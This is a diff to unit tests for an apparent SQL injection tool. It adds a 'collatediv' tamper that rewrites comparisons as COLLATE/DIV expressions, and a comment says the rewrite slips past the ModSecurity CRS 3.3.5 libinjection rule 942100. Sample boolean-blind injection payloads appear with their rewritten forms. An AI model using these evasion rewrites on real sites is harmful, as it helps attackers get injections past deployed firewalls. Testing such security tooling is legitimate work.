@@ -44,6 +44,11 @@ class TestCandidateRanking(unittest.TestCase):
         self.assertLess(cands.index("equaltolike"), cands.index("randomcase"))
         self.assertLess(cands.index("between"), cands.index("space2comment"))
 
+    def test_collatediv_is_offered(self):
+        # the COLLATE/DIV rewrite is the one measured to get through CRS 3.3.5 libinjection
+        # (rule 942100) at paranoia level 2 and 3, so it must be in the candidate list
+        self.assertIn("collatediv", candidateTampers())
+
     def test_no_dbms_prefiltering(self):
         # DBMS compatibility is verified at runtime (detection re-run through the tamper), not here,
         # so the full candidate set is offered regardless of any guessed back-end DBMS
@@ -70,6 +75,9 @@ class TestCandidateChains(unittest.TestCase):
         self.assertTrue(all(len(chain) == 2 for chain in chains))
         self.assertEqual(len(chains), len(set(chains)))
 
+    def test_collatediv_chain_is_offered(self):
+        self.assertIn(("collatediv", "randomcase"), candidateChains())
+
     def test_every_chain_member_is_a_real_tamper(self):
         for chain in candidateChains():
             for name in chain:
@@ -88,6 +96,14 @@ class TestLoadTamper(unittest.TestCase):
         self.assertEqual(fn.__name__, "between")
         # the loaded function is the real tamper transform
         self.assertEqual(fn(payload="1 AND A>B"), "1 AND A NOT BETWEEN 0 AND B")
+
+    def test_collatediv_transform(self):
+        fn = loadTamper("collatediv")
+        self.assertEqual(fn(payload="1' AND 4166=4984 AND (9613=9613"),
+                         "1' AND(4166 COLLATE utf8mb4_bin DIV 4984) AND(9613 COLLATE utf8mb4_bin DIV 9613)AND '1")
+        # a larger left operand must not turn the division into 1 (which would make FALSE look TRUE)
+        self.assertEqual(fn(payload="1 AND 9004=3166"),
+                         "1 AND(3166 COLLATE utf8mb4_bin DIV 9004)AND '1")
 
     def test_missing_returns_none_or_raises(self):
         # a non-existent script must not silently yield a bogus callable
